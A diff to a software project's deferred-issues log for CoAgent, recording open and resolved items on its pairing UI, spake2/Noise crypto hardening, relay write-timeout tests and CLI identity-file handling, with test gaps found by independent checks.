+- Note (WIZARD, 2026-12-08; APP-FIX check, Note on its third appended entry): the third entry APP-FIX appended (the daemon lane's, on the Activity rule written twice) names the coordinator's seat in its title where it should say "the coordinator's point 5"; the older entry is left as written.
+- [ ] root workspace: `cargo` warns "unused workspace dependency `rand_core`"
+  - Where: `Cargo.toml:38` (the repository root's `[workspace.dependencies]`, `rand_core = { version = "=0.6.4", … }`)
+  - Symptom: every root build prints `warning: unused workspace dependency rand_core` (`cargo::unused_workspace_dependencies`, warn by default); it does not fail a build or clippy
+  - Why deferred: the root workspace and `crates/` are not lane WIZARD's files; the line is already on main at the wizard's base
+  - Discovered: 2026-12-08 during WIZARD (the part-2 suite on the merged main)
+- [ ] app (WIZARD): screen 4's "in use" knows only what CoAgent's program reports
+  - Where: `apps/desktop/src-tauri/src/setup/addon.rs` (`in_use_from`), `commands.rs` (`cmd_addon`)
+  - Symptom: Replace moves the add-on folder aside when the program reports no live session and no waiting invitation, or when no program runs; a Claude window CoAgent opened (lane LAUNCH) with no session is not seen by that status, and a move while it is open leaves it without its add-on folder until it is restarted
+  - Why deferred: no status names Claude windows that hold the add-on folder; the lane passes what exists (the module doc names the bound)
+  - Discovered: 2026-12-08 during WIZARD part 2
+- Note (PAIR-HARDEN, 2026-12-11), on "Trust-read n-1: `spake2` 0.4 accepts the identity point and a small-order element": DONE. `pake::pake_raw_key` now refuses, before `finish`, a 33-byte peer message whose element decodes to a small-order point, with the error `finish`'s refusals map to; the pairing fails at that message on that side. Measured on the eight `EIGHT_TORSION` points and six non-canonical spellings of small-order points, on both sides, and through `Pairing::handle` on the inviter (tests `crates/coagent-crypto/tests/ph_pake.rs`; red `pake_small_order_ok` under `COAGENT_RED_PAIR`, runner `scripts/red-controls-pair.sh`; `docs/CRYPTO-GLUE.md` G-5).
+- Note (PAIR-HARDEN, 2026-12-11), on "Sentences in two crates' comments that the trust read of lane PAIR-CODE found false (finding m-2)": DONE. The ready patch is applied as it is (`pairing.rs`, `handshake.rs`, doc-comment lines only), and the `PairingContext::relay` doc line in `pake.rs` (trust-read table (b)) now says what the daemon writes there (the coordinator's ruling).
+- Note (PAIR-HARDEN, 2026-12-11), on "No test exercises a self-consistent small-order ephemeral or static end to end": DONE for first contact (XX). A hand-rolled Noise peer built from `snow::types` and snow's default resolver (`crates/coagent-crypto/tests/ph_noise_peer.rs`, no new dependency) sends self-consistent messages; a small-order ephemeral in XX messages 1 and 2 and a small-order static (not all-zero, valid binding signature) in XX messages 2 and 3 are each refused `BadKey`, and each is accepted with its red on (`eph_xx_msg1`, `eph_xx_msg2`, `small_order_ok`, rows in `scripts/red-controls-pair.sh`). The KK half stays open (next entry).
+- [ ] No test exercises a self-consistent small-order ephemeral in KK messages 1 and 2
+  - Where: `crates/coagent-crypto/src/kk.rs`, `noise.rs` `read_starting_with_e` (positions `KkMsg1`, `KkMsg2`; red rows `eph_kk_msg1`, `eph_kk_msg2` go red on the error kind only)
+  - Symptom: the KK positions' refusal is not shown to be the check's rather than an AEAD failure's
+  - Why deferred: lane PAIR-HARDEN covered first contact (XX) only (the coordinator's ruling); the hand-rolled peer in `tests/ph_noise_peer.rs` can be extended to `Noise_KK_25519_ChaChaPoly_BLAKE2s`
+  - Discovered: 2026-12-11 during PAIR-HARDEN (the KK half of the entry above)
+- Note (PAIR-HARDEN, 2026-12-11), on "`ChannelMap::open` without a time argument judges a verify window against the last time the map was told": doc comment only (the coordinator's ruling). `open`'s doc now says a verify window is judged against the last `tick`, and that a caller that receives ceremony records must use `open_at` (the daemon does). The behaviour is unchanged and stays open for a future caller of `open`; both code fixes touch files outside that lane (a roster test, two gate files).
+- [ ] app (LINK-UI): the `invite_code` answer reaches the app's client in a `serde_json::Value`, which is not wiped
+  - Where: `apps/desktop/src-tauri/src/client.rs` `Client::call` (the reply read with `recv_json_line::<Value>`), then `link::invite_view`
+  - Symptom: the short code (SECRET) lies in the reply's `Value` and its read buffer until they are freed, unwiped; the app's own copy (`link::InviteView`) is wiped on drop, and the PC's code lives in `Zeroizing` from the command's first line. The page's copy (a JS string) cannot be wiped (as the long line's, README)
+  - Why deferred: wiping the reply needs a change to `Client::call` and the IPC read, outside lane LINK-UI's `client.rs` grant (variants and arms only)
+  - Discovered: 2026-12-11 during LINK-UI
+- [ ] app (LINK-UI): the PC's tray line reads "Session: on" after `session_start` even when the `join_code` that follows is refused
+  - Where: `apps/desktop/src-tauri/src/service/mod.rs` (the PC arm of `session_start` sets `Line::SessionOnPc`), called by `cmd_join_code` (`link::join_press`)
+  - Symptom: a mistyped address or a refused code leaves the PC's tray saying the session is on, while no session or pairing exists
+  - Why deferred: `service/**` is forbidden to lane LINK-UI; SERVICES' rule for the PC line
+  - Discovered: 2026-12-11 during LINK-UI (brief item 4)
+- [ ] app (LINK-UI): `app.js`'s End confirm says "There was no session (placeholder)" after it cancelled a waiting code
+  - Where: `apps/desktop/ui/app.js` `endSession` (the line for `cmd_end` answering `false`); the daemon's `end` answers `{"ended": false}` when it cancelled a waiting code (trust-read n-3 above)
+  - Symptom: the owner ends a waiting code from the tray's End session and reads that there was no session, while the code was cancelled. The linking screen's own "Make a new code" does not show that line (test `lk_page_mac_new_code`)
+  - Why deferred: an `app.js` line outside lane LINK-UI's grant (only line 46 was granted, ruling D.2)
+  - Discovered: 2026-12-11 during LINK-UI (brief item 4)
+- [ ] app (LINK-UI, the coordinator's ruling A.4): the PC shows ONE sentence for every `invite_refused` answer of `join_code`
+  - Where: `apps/desktop/src-tauri/src/client.rs` (`ClientError::Refused` keeps the refusal's code only), `link::join_words`
+  - Symptom: the owner cannot tell a typo ("code not readable"), an unusable address, a code refused by the relay (used, expired, unknown, or nothing at the address), a failed pairing and a dead code apart; the sentence always points to the safe act (check the address; else a new code on the Mac). Option b (the client maps the daemon's five fixed texts to a closed set) would tell them apart
+  - Why deferred: ruled a for this round; b changes `Client::call` and `ClientError`, outside the round's `client.rs` grant
+  - Discovered: 2026-12-11 during LINK-UI
+- [ ] app (LINK-UI, ruling D.1): the Mac's 60 s wait before "The PC did not finish the link" is a placeholder, unmeasured on a home network
+  - Where: `apps/desktop/src-tauri/src/link.rs` `PC_FINISH_WAIT_S`, `apps/desktop/ui/link.js` `LINK_FINISH_WAIT_MS` (held equal by `lk_page_mac_pc_did_not_finish`)
+  - Symptom: on a slow home network the PC may attach later than 60 s after the Mac's side completed, and the Mac would then offer "Make a new code" (which ends a link still forming); or the wait may be needlessly long
+  - Why deferred: needs the first two-machine session to measure the time from the Mac's `done` to `connected`
+  - Discovered: 2026-12-11 during LINK-UI
+- [ ] app (LINK-UI): the page cannot tell an unknown pairing state word from "failed" when no session is on record
+  - Where: `apps/desktop/src-tauri/src/views.rs` `status_view` (`invitation_waiting` is `pairing.state == "waiting"`; the word itself is dropped), `apps/desktop/ui/link.js` rule (4)
+  - Symptom: ruling D.4 (an unknown word reads as still forming) holds today because the inviter puts its session on record before leaving `waiting` (`engine.rs` `convener_setup`), so every non-waiting word with a session is rule (3); a future daemon that left `waiting` for a new word BEFORE making its session would be read by rule (4), "The link did not complete", until the session appears. Rule (3)'s 60 s line also applies to such a word (as to `done` today)
+  - Why deferred: carrying the state word to the page is a `views.rs` change, forbidden to lane LINK-UI; noted for the sister lane that adds the word
+  - Discovered: 2026-12-11 during LINK-UI
+- [ ] app (LINK-UI): the long line's result on the PC still reads "Linked (placeholder)" after `cmd_join` answers paired
+  - Where: `apps/desktop/ui/app.js` line 83 (`useInvite`, inside the closed "If the code does not work: the long line" disclosure)
+  - Symptom: the long-line path says "Linked" when only the pairing completed (the same claim ruling D.2 removed from line 46); the short-code path says "The Mac answered. Now compare the check words on both screens." instead
+  - Why deferred: `app.js` outside line 46 is forbidden to lane LINK-UI (ruling D.2); `lk_page_no_linked_outside_link_js` pins the line so that a change to it is seen
+  - Discovered: 2026-12-11 during LINK-UI
+- [ ] app (LINK-UI, check verdict Minor 7, `gate_LINK_UI_verdict.md:162`): the check-words button (`verify-start`) can be pressed before any link exists
+  - Where: `apps/desktop/ui/index.html` (screen 6, `verify-start`, never `hidden`)
+  - Symptom: a press before any link sends `cmd_verify_start` on that machine; the daemon refuses it and the page shows the refusal (not misleading, but the brief's R7 "shown once linked" does not hold as built)
+  - Why deferred: the coordinator's ruling (ADDENDUM-3 item 7): hiding it until a link exists would take the button away from the long line's join (`app.js` `useInvite` never unhides it, and `app.js` is outside the lane's grant) and from a page opened on a link already made
+  - Discovered: 2026-12-11 during the LINK-UI check
+- [ ] app (LINK-UI, check verdict Minor 8, `gate_LINK_UI_verdict.md:163`): an unknown pairing state word with NO session on record reads as failure on the Mac
+  - Where: `apps/desktop/ui/link.js` `linkCheck` rule (4); `apps/desktop/src-tauri/src/views.rs` drops the state word
+  - Symptom: not producible by the daemon at the lane's base (the inviter puts its session on record before leaving `waiting`); a future daemon that leaves `waiting` for a new word before making its session would see "The link did not complete. Make a new code." while the link forms
+  - Why deferred: the owner's or the coordinator's choice (the view carries the word, or the page treats an unknown word as forming); `views.rs` is outside the lane
+  - Discovered: 2026-12-11 during the LINK-UI check
+- [ ] app (LINK-UI, check verdict Minor 9, `gate_LINK_UI_verdict.md:164`): two PC sentences are wider than what happened
+  - Where: `apps/desktop/src-tauri/src/link.rs` `PC_CODE_REFUSED`, `join_words` (`state_not_saved` → the client's line)
+  - Symptom: "The code or the address was not accepted…" is also shown when the daemon's "pairing failed" comes from the 600 s time-out, from the owner's own End, or from the Mac leaving; a `state_not_saved` after the welcome shows a refusal (and Link again) on a link that is made
+  - Why deferred: these are sentences the owner reads: his to choose; no wording changed in the lane
+  - Discovered: 2026-12-11 during the LINK-UI check
+- [ ] app (LINK-UI, check verdict finding 11 Notes, `gate_LINK_UI_verdict.md:167-169`, `:34`): four product notes
+  - Where: `apps/desktop/ui/link.js` (`linkJoin`, `linkCheck`); the brief's promise; `apps/desktop/src-tauri/Cargo.toml` (tauri features)
+  - Symptom: (1) a blank code on the PC is silent (nothing is sent and nothing is said); (2) when every status read fails, the Mac's countdown still ends in "The link did not complete. Make a new code." (kept by ADDENDUM-3 for a read that fails at or after 0 s while the code waited); (3) the promise "the page holds it only in the one field that shows it" is wider on the PC: the code also lives in `linkJoin`'s local `code` across the `await` and in the `invoke` payload; (4) tauri's `tracing` feature would record invoke bodies (the code) in spans, and no test pins that the feature stays off
+  - Why deferred: (1) and (2) are owner words or behaviour choices; (3) is the promise's wording; (4) needs a test reading `Cargo.toml`/`Cargo.lock`, files outside the lane (Cargo files are forbidden to it)
+  - Discovered: 2026-12-11 during the LINK-UI check
+- [ ] app (LINK-UI, second check Major L-M1, `gate_LINK_UI_2_verdict.md:332-337`): the page's routes rule does not see the Mac's code shown through a template string
+  - Where: `apps/desktop/src-tauri/tests/as_short_code_is_inert.rs` (`positive_rule` reads `split_js`'s `bare` view, in which the inside of a template string, `${…}` included, is blanked; `route_needles` has no needle for it); no `lk_page` case asserts that only `code-show` holds the code
+  - Symptom: a hole in the tests, not a leak: with `` say("code-result", `${v.code}`); `` added to `ui/link.js` in a copy, the tests the check ran on it stayed green (`(A) on link.js: []`, `(B) on link.js: []`; `lk_page`, `as_web_view_rules`, `lk_words` ok) while the page showed the code in `code-result`; at `179f738` no run of the check found the code in a second page element
+  - Why deferred: recorded at landing by the coordinator's ruling, not built; the check's fix in words: let (A) read names inside `${…}`, or refuse template strings in `link.js` with a red control; and an `lk_page` assertion that after the Mac's press no element but `code-show` holds the code
+  - Discovered: 2026-12-12 during the second LINK-UI check
+- [ ] app (LINK-UI, second check Major L-M2, `gate_LINK_UI_2_verdict.md:339-344`): the join outcomes' output scan can be ignored without any test noticing
+  - Where: `apps/desktop/src-tauri/tests/as_join_blob_not_logged.rs` (the outcomes closure's `output_clean` call; `OUTPUT_CHECKS` counts calls, not results that were used)
+  - Symptom: a hole in the tests, not a leak: with that call's result thrown away (`let _ = output_clean(what, &o, secrets);`) in a copy, `as_join_blob_not_logged` stayed green (10 result lines ok, "output checks 11"), so a code printed by a JOIN child in outcomes (v) to (viii) would pass; at `179f738` no run of the check found the code in any child's output
+  - Why deferred: recorded at landing by the coordinator's ruling, not built; the check's fix in words: count failures as well as calls and assert that the only failures were the controls', or give the outcomes closure a planted control (a JOIN child with `AS_CODE_CHILD_PLANT`) that must fail
+  - Discovered: 2026-12-12 during the second LINK-UI check
+- [ ] app (LINK-UI, second check Minor L-m1, `gate_LINK_UI_2_verdict.md:347-353`): `disabled/` on a field or button is unseen, and the test fails by a crash, not by its check
+  - Where: `apps/desktop/src-tauri/tests/as_short_code_is_inert.rs` (`has_attr`; red control 9's anchor is the whole tag text)
+  - Symptom: a hole in the tests: with the `code-entry` tag ending `disabled/>` in a copy of `ui/index.html`, `check` passed, and the test went red only because red control 9's anchor no longer matched (a panic in `as_scan`); at `179f738` the test is green on the page as it is
+  - Why deferred: recorded at landing by the coordinator's ruling, not built; the check's fix in words: strip a trailing `/` from each attribute word before comparing, anchor the controls on the element's `id`, and add a `disabled/` control
+  - Discovered: 2026-12-12 during the second LINK-UI check
+- [ ] app (LINK-UI, second check Minor L-m2, `gate_LINK_UI_2_verdict.md:355-358`): the status read due at 0 s is pinned only for lives of an even number of seconds
+  - Where: `apps/desktop/ui/link.js` (`due = true` at 0 s); every `lk_page` case uses a life of 600 s or 6 s
+  - Symptom: a hole in the tests: with `due = true;` changed to `due = due;` in a copy, `lk_page` stayed green, and for a life of 7 s the read at 0 s moved from 7 s to 8 s; the daemon at the lane's base answers 600 s for every code
+  - Why deferred: recorded at landing by the coordinator's ruling, not built; the check's fix in words: an `lk_page` case with `expires_in_s` 7 asserting a status read at 7 s
+  - Discovered: 2026-12-12 during the second LINK-UI check
+- [ ] app (LINK-UI, second check Minor L-m3, `gate_LINK_UI_2_verdict.md:360-363`): the failed-read rule's branch for "no status read yet" is unpinned
+  - Where: `apps/desktop/ui/link.js` (the failed-read rule, with `linkLast` still null)
+  - Symptom: a hole in the tests: with the rule narrowed to `linkExpired && linkLast === "waiting"` in a copy, `lk_page` stayed green, and a page whose every status read fails from the press kept its error line for ever and never ended the code (at `179f738` it ends the code at 0 s)
+  - Why deferred: recorded at landing by the coordinator's ruling, not built; the check's fix in words: an `lk_page` case in which every status read fails from the press, asserting the failure line and `code-new` shown at 0 s
+  - Discovered: 2026-12-12 during the second LINK-UI check
+- [ ] app (LINK-UI, second check Minor L-m4, `gate_LINK_UI_2_verdict.md:365-368`): the module doc of `as_short_code_is_inert.rs` claims more than its check (A) reads
+  - Where: `apps/desktop/src-tauri/tests/as_short_code_is_inert.rs` (module doc, the sentence on what (A) reads)
+  - Symptom: the doc says a copy made by a route that names neither `code` nor `v` is outside (A); a route that does name `v.code`, inside a template string's `${…}`, is outside (A) too (L-M1)
+  - Why deferred: recorded at landing by the coordinator's ruling, not built; the check's fix in words: say that template-string interiors are outside (A), or close L-M1
+  - Discovered: 2026-12-12 during the second LINK-UI check
+- [ ] app (LINK-UI, second check Notes L-n1 to L-n6, `gate_LINK_UI_2_verdict.md:370-376`): six notes on the tests and the page
+  - Where: `apps/desktop/src-tauri/tests/as_join_blob_not_logged.rs`, `apps/desktop/ui/link.js`, `apps/desktop/src-tauri/tests/lk_support/page.js`
+  - Symptom: (L-n1) scan (iii)'s output check, given an empty output in a copy, stays green (disclosed by the lane); (L-n2) a test run leaves four files beside its run folder in the test scratch (`jc0-code`, `jc0-code.dir`, `jc0-planted`, `jc0-planted-word`); (L-n3) the `link.js` comment "A link the PC finishes in the code's last seconds therefore still reads as finishing, then answered." holds only when the status reads at and after 0 s succeed; (L-n4) a failed status read's line stays beside the live code through later "waiting" reads, because nothing clears `code-result` on a waiting read; (L-n5) the harness's `hiddens` history records only values the page sets, so a `code-new` visible from the start is unseen; (L-n6) two `link.js` hunks of the fix round are comment only
+  - Why deferred: recorded at landing by the coordinator's ruling, not built; the check's fixes in words: (L-n1) as L-M2, a check that the scanned output is the child's; (L-n2) put the files inside the run folder or quarantine them at the end; (L-n4) clear the line on the next successful read, with the owner's wording unchanged
+  - Discovered: 2026-12-12 during the second LINK-UI check
+- [ ] app (LINK-UI, the coordinator's finding C-1 on its own fix order, `gate_LINK_UI_2_verdict.md:379-382`; for the owner): a status read that fails at or after the code's 0 s, while the last status said waiting, ends the code on the Mac
+  - Where: `apps/desktop/ui/link.js` (the failed-read rule, as the fix order asked for it)
+  - Symptom: if a status read of the Mac fails at or after the code's 0 s while the last status said waiting, the Mac shows "The link did not complete. Make a new code." even if the PC joined in the code's last seconds; whether such a read can fail then on a real daemon is NOT ESTABLISHED
+  - Why deferred: the fix order chose this behaviour; whether to keep it is the owner's choice
+  - Discovered: 2026-12-12 during the second LINK-UI check
+- [ ] app (LINK-UI, the coordinator's finding C-2 on its own fix order, `gate_LINK_UI_2_verdict.md:383`; for the owner): a state the owner sees with no sentence
+  - Where: `apps/desktop/ui/link.js` (after 0 s while the status still says waiting)
+  - Symptom: after the Mac sleeps, the status can still say waiting past the page's 0 s; the Mac then shows no code, no countdown, no line and no button, and keeps reading until the program decides
+  - Why deferred: whether a sentence is shown for this state, and its words, is the owner's choice
+  - Discovered: 2026-12-12 during the second LINK-UI check
+- [x] Slow-reader WRITE-timeout path has no integration test (entry above, 2026-11-17): DONE by lane RELAY-NOTES, 2026-12-11. `crates/coagent-relay/tests/rn_slow_reader.rs`, black box over the real relay with `Limits` set by the test (`write_timeout` 2 s, the default 2 MiB pair buffer, byte and frame budgets out of reach): (a) `a_receiver_that_stops_reading_is_cut_by_the_write_timeout`: a receiver that never reads while six senders fill their pair buffers toward it is cut as `slow_reader`, one connection fewer, no other cut, and the relay keeps serving the bystander, a sender and a second channel; (b) `control_a_receiver_that_reads_and_acknowledges_is_not_cut`. No throttled socket was needed: measured on loopback (macOS, kernel buffers up to 4 MiB each way), 12 MiB toward a receiver that never reads stalled the relay's writes; the cut came between 2006 and 2022 ms (twenty runs in a row at the lane's head; machine shared with other builds) after the first send. Which path cut: nothing in the relay exposes a per-connection queue figure, so the test cannot assert it; the queue path is out of reach by construction (nobody acknowledges, so queued bytes are at most the six pair buffers, 12 MiB, under `out_queue_bytes` 14 MiB), red control M122 (write timeout ignored) turns (a) red, and disabling the queue cut by hand leaves (a) green. See the open entry below.
+- [x] Identity-file directories above the parent are not checked; a parent that is a symbolic link is judged by its target (entry above, 2026-11-17): STATED LIMIT by the coordinator's ruling (parent only), recorded by lane RELAY-NOTES, 2026-12-11. No code: the help (`args.rs` `USAGE`), the CLI README ("What is and is not checked", "Bounds") and the module comment of `identity_file.rs` already say that folders above the file's folder are not checked, as the owner's ruling requires (say exactly what is and is not checked). The symbolic-link half stays as stated in the module comment.
+- [x] Creating an identity file needs a filesystem with hard links (entry above, 2026-11-17): STATED LIMIT by the coordinator's ruling, recorded by lane RELAY-NOTES, 2026-12-11. No code; the CLI README "Known limits" now has a bullet: creating an identity file needs a file system with hard links; on FAT, exFAT and some network file systems the start is refused with "could not link the new identity file" and nothing is left behind (from the code's temporary-file guard; not run on such a file system).
+- [x] Identity-file leftover cleanup compares names case-sensitively on a case-insensitive file system (entry above, 2026-11-17): DONE by lane RELAY-NOTES under the coordinator's ruling, 2026-12-11. `identity_file::remove_leftovers` compares names as bytes (no lossy conversion), and a leftover whose name differs from the file's in ASCII letter case alone is removed when the file system confirms that the two spellings are one file (both regular files, links not followed, same device and inode) and is skipped otherwise (the code's rule; which branches were run is said below). `is_temp_name_of` is unchanged. Tests in `crates/coagent-cli/tests/rn_identity_notes.rs`: `a_start_in_another_letter_case_removes_the_leftovers_of_the_same_file`, `an_unconfirmed_leftover_in_another_letter_case_is_kept`, `a_leftover_whose_spelling_is_a_symbolic_link_is_kept`, `non_utf8_names_are_compared_as_bytes`; each finds the kind of file system it runs on and checks what that kind must give. Run by the lane on a case-sensitive file system (APFS, case-sensitive) only: there the case-sensitive branches pass and the case-insensitive branches did not run (see the open entry below). Red control M126 (the inode confirmation removed). Still not matched: a name that differs in a non-ASCII letter's case or in Unicode normalisation (fails safe; CLI README "Known limits").
+- [x] Equivalent or cosmetic survivors of the second identity gate (entry above, 2026-11-17): DONE by lane RELAY-NOTES, 2026-12-11, tests only (no text or behaviour change): N07 `crates/coagent-relay/tests/rn_identity_blob.rs` `a_crlf_version_3_first_line_is_refused_as_an_unknown_version`; N26 `crates/coagent-cli/tests/rn_identity_notes.rs` `a_leftover_that_cannot_be_removed_refuses_the_start`; N33 the same file, `the_stdin_deadline_reports_how_many_bytes_arrived`. Red controls M123, M124, M125.
+- [x] Help text describes an access-control entry as "a line beginning with a number" (entry above, 2026-11-17): DONE by lane RELAY-NOTES, 2026-12-11. The help and the CLI README now say: "an indented line that starts with a number under the file (such as ` 0: group:everyone allow read`) is an access-control entry, and `ls -l` then shows `+` or `@` after the permissions" (the coordinator's ruling; the owner sees the sentence at landing). Pinned by `help_and_readme_say_what_is_and_is_not_checked`.
+- [ ] The relay's write-timeout test cannot show which path cut the receiver
+  - Where: crates/coagent-relay/tests/rn_slow_reader.rs; `StatsSnapshot` (server.rs) has no per-connection queue figure and `ConnHandle::queued_bytes` (state.rs) is not reachable from `RelayHandle`
+  - Symptom: the write-timeout path and the outbound-queue path both count as `slow_reader`; the test rules the queue path out by construction and by red controls (M122 red, the queue cut disabled by hand green), not by an assertion
+  - Why deferred: exposing a queue figure changes the relay's public API (`server.rs`), outside lane RELAY-NOTES
+  - Discovered: 2026-12-11 during RELAY-NOTES (A1)
+- [ ] The letter-case leftover tests have not been run on a case-insensitive file system
+  - Where: crates/coagent-cli/tests/rn_identity_notes.rs (`a_start_in_another_letter_case_*`, the second start of `an_unconfirmed_leftover_in_another_letter_case_is_kept`)
+  - Symptom: their scratch folders live under `$TMPDIR`; the lane's runs used a case-sensitive volume, so the branches that remove a confirmed case-variant leftover were not observed
+  - Why deferred: no case-insensitive file system was available inside the project folder (a disk image could not be attached); running with `TMPDIR` on the start-up disk writes outside it and waits for the coordinator's ruling
+  - Discovered: 2026-12-11 during RELAY-NOTES (A4 (a))
+- [x] The letter-case leftover tests have not been run on a case-insensitive file system (entry above, 2026-12-11): RUN by lane RELAY-NOTES, 2026-12-11, under the coordinator's ruling, with `TMPDIR` on a case-insensitive APFS folder: at the lane's head `a_start_in_another_letter_case_removes_the_leftovers_of_the_same_file` and `an_unconfirmed_leftover_in_another_letter_case_is_kept` pass (case-insensitive branches); at the base both fail (the leftover is not removed: 0 removed where 1 is expected); with red control M126's mutation `an_unconfirmed_leftover_in_another_letter_case_is_kept` fails and the confirmed case of `a_start_in_another_letter_case_*` passes. `a_leftover_whose_spelling_is_a_symbolic_link_is_kept` skips there by design, and `non_utf8_names_are_compared_as_bytes` skips on APFS (non-UTF-8 names refused) on both kinds.
+- [ ] The relay's write timeout at the flush site has no test
+  - Where: crates/coagent-relay/src/server.rs `write_flush` (the timeout at `:586` at commit 82c0fc5); crates/coagent-relay/tests/rn_slow_reader.rs
+  - Symptom: the slow-reader test is cut at the send site (`server.rs:539`/`:542` at 82c0fc5); with the flush-site timeout ignored the test stays green (the independent check's mutant Y-3), so a stall that shows at the flush and not at the send is not covered by a test
+  - Why deferred: left out of the fix round by the coordinator's ruling; `server.rs` is outside the lane
+  - Discovered: 2026-12-12 during RELAY-NOTES (the independent check of 82c0fc5)
+- [ ] Two equivalent mutants of the letter-case rule (a note; nothing to fix)
+  - Where: crates/coagent-cli/src/identity_file.rs `remove_leftovers`, the two `is_file()` tests inside the confirmation of a leftover in another letter case
+  - Symptom: making either `is_file()` test always true changes no outcome, because an equal device and inode already mean one file, whose type is the same under both names; recorded so a later check does not count them as survivors
+  - Why deferred: nothing to fix (equivalent mutants, the independent check's X-4 and X-5)
+  - Discovered: 2026-12-12 during RELAY-NOTES (the independent check of 82c0fc5)
+- [ ] Part Z of lane RELAY-NOTES (wiping the relay's TLS key on drop) still waits for the coordinator's addendum
+  - Where: the two open entries above, "The relay's TLS key is not wiped from memory on drop" and "`coagent_relay::TlsIdentity` and `IdentityBlob` do not wipe their key bytes on drop"
+  - Symptom: the key bytes are not wiped from memory when dropped (as those entries say)
+  - Why deferred: another lane holds `Cargo.lock` this round; Part Z is done when the coordinator's addendum says so
+  - Discovered: 2026-12-12 during RELAY-NOTES (fix round)
+- [x] Help text describes an access-control entry (the DONE line above, 2026-12-11): CORRECTED by lane RELAY-NOTES, 2026-12-12, by the coordinator's ruling. The words "and `ls -l` then shows `+` or `@` after the permissions" were replaced, because `ls -l` prints `@` also for a file with no access-control entry (on macOS most files carry an extended attribute). The help and the CLI README now say: "an indented line that starts with a number under the file (such as ` 0: group:everyone allow read`) is an access-control entry. Use `ls -le` for this, not `ls -l`: the `@` that `ls -l` prints after the permissions also appears on files that have no access-control entry", pinned by `help_and_readme_say_what_is_and_is_not_checked`.
+- [ ] cli (RELAY-NOTES, second check Note 2, `gate_RELAY_NOTES_2_verdict.md:24,89-98,144`): why one by-hand run of red control M129 recompiled crates is not established
+  - Where: `crates/coagent-relay/red-controls/run.py` row M129 (`-p coagent-cli --test rn_identity_notes the_public_matcher`), run by hand a second time in the same copy with `TMPDIR` on a case-insensitive folder
+  - Symptom: the lane's second run compiled 7 crates; the check's four runs of the row's own arguments, in its own copy, compiled 0, 0, 0 and 0; `TMPDIR` is not among the `rerun-if-env-changed` variables of `ring`'s build script; the run's outcome did not move (the same mutated source, red at `rn_identity_notes.rs:483:5`)
+  - Why deferred: a record, not a fault in the product; the cause is NOT ESTABLISHED (a variable watched by that build script differing between the lane's two shells is not ruled out)
+  - Discovered: 2026-12-12 during the second RELAY-NOTES check
+- [ ] cli (RELAY-NOTES, second check Note 3, `gate_RELAY_NOTES_2_verdict.md:118,145`): one more equivalent mutant of the letter-case rule (a note; nothing to fix)
+  - Where: `crates/coagent-cli/src/identity_file.rs` `remove_leftovers`, the device-and-inode comparison that confirms a leftover in another letter case
+  - Symptom: the check's mutant Z-2 (`a.ino() == b.ino()`) moved no outcome on either kind of `TMPDIR`: both names are regular files in one folder, so they are on one device
+  - Why deferred: nothing to fix; recorded so that a later check does not count it as a survivor
+  - Discovered: 2026-12-12 during the second RELAY-NOTES check
+- [ ] cli (RELAY-NOTES, the second check's finding on the coordinator's fix order, `gate_RELAY_NOTES_2_verdict.md:150,167-170`; for the owner): the CLI README's leftover sentence says "exactly that pattern", which is narrower than the code
+  - Where: `crates/coagent-cli/README.md` lines 40-42 at `ec3e8ac`
+  - Symptom: the README says each start "removes leftover files of exactly that pattern"; the module doc of `crates/coagent-cli/src/identity_file.rs` at `ec3e8ac` says that a `<name>` that differs in ASCII letter case alone counts when the file system confirms that both spellings are one file
+  - Why deferred: the README's words are the owner's to approve; left as the fix order said
+  - Discovered: 2026-12-12 during the second RELAY-NOTES check
+- [ ] cli (RELAY-NOTES, the second check's finding on the coordinator's fix order, `gate_RELAY_NOTES_2_verdict.md:108,150,171-173,181`; for the owner): two CLI README sentences on what `ls -l` shows disagree with the check's probe
+  - Where: `crates/coagent-cli/README.md` line 48 ("while `ls -l` still shows `-rw-------`") and lines 96-97 ("`ls -l` then shows `-rw-------@` or `-rw-------+`"), at `ec3e8ac`
+  - Symptom: in the check's probe, a file with an access-control entry, a file with an extended attribute and a plain file each printed `-rw-r--r--@` under `ls -l`, and none of the three printed `+`; the line ` 0: group:everyone allow read` appeared under `ls -le` for the file with the access-control entry alone
+  - Why deferred: the README's words are the owner's to approve; left as the fix order said (the new help sentence beside them, "Use `ls -le` for this, not `ls -l`", is shown to the owner at landing)
+  - Discovered: 2026-12-12 during the second RELAY-NOTES check
+- [ ] cli (RELAY-NOTES, second check, `gate_RELAY_NOTES_2_verdict.md:7,66,79-86,164`; for the owner): two of the letter-case tests skip when `TMPDIR` is on a case-insensitive file system
+  - Where: `crates/coagent-cli/tests/rn_identity_notes.rs` (`a_leftover_of_another_file_in_another_letter_case_is_kept`, `a_start_through_a_link_keeps_the_leftover_of_the_real_file`); `crates/coagent-relay/red-controls/run.py` rows M127 and M128
+  - Symptom: with `TMPDIR` on a case-insensitive file system both tests print SKIPPED and pass, and the check's `run.py` whole there reported M127 and M128 STILL GREEN and ended `red controls: 2 PROBLEM(S)`, exit 1; with `TMPDIR` on a case-sensitive folder each row was red at its named assertion
+  - Why deferred: by design, as the check records it; a run meant to hold these two rules sets `TMPDIR` to a case-sensitive folder
+  - Discovered: 2026-12-12 during the second RELAY-NOTES check
+- [x] Resolved (ROSTER-NOTES, 2026-12-11, the coordinator's ruling 1 (c)): the entry "A removed member's device keys may reappear in a later version under a new key id" (delta gate R2-11)
+  - Where: crates/coagent-roster/src/lib.rs (`ValidRoster`'s private record of removed entries' keys, carried by `RosterChain::apply_with_report`); src/intake.rs check 7; src/deputy_intake.rs; src/proposal.rs `propose`
+  - What changed, under the coordinator's ruling: the starter's intake, the deputy's intake and `propose` refuse a candidate whose signing key or Noise key belonged to an entry the deciding chain saw removed (`CandidateRemoved`); members' validators stay key id only, and the starter's direct invitation stays open (the coordinator's ruling 2); what stays open is in the OPEN entries below (tests `tests/rn_removed_keys.rs`)
+- [x] Resolved (ROSTER-NOTES, 2026-12-11, under the coordinator's ruling 12): the entry "`Envelope.sig` doc says 'over the canonical encoding of the other fields'"
+  - Where: crates/coagent-proto/src/envelope.rs (doc lines of `Envelope::sig` and `EnvelopeDraft::sig` only)
+  - What changed, under the coordinator's ruling: the doc names the audit layer's event-header signature, the header body it covers, and the fields it does not cover; it does not say the daemon produces it today
+- [x] Resolved in part (ROSTER-NOTES, 2026-12-11, the coordinator's ruling 1 (c) and 4): the entry "A removed person can be re-proposed under the same signing key with a new Noise key"
+  - What changed, under the coordinator's ruling: refused at the starter's intake, the deputy's intake and `propose` when the deciding chain saw the removal (as the R2-11 entry above); `check_proposal_shape` I-6 is unchanged (key id only), by the coordinator's ruling
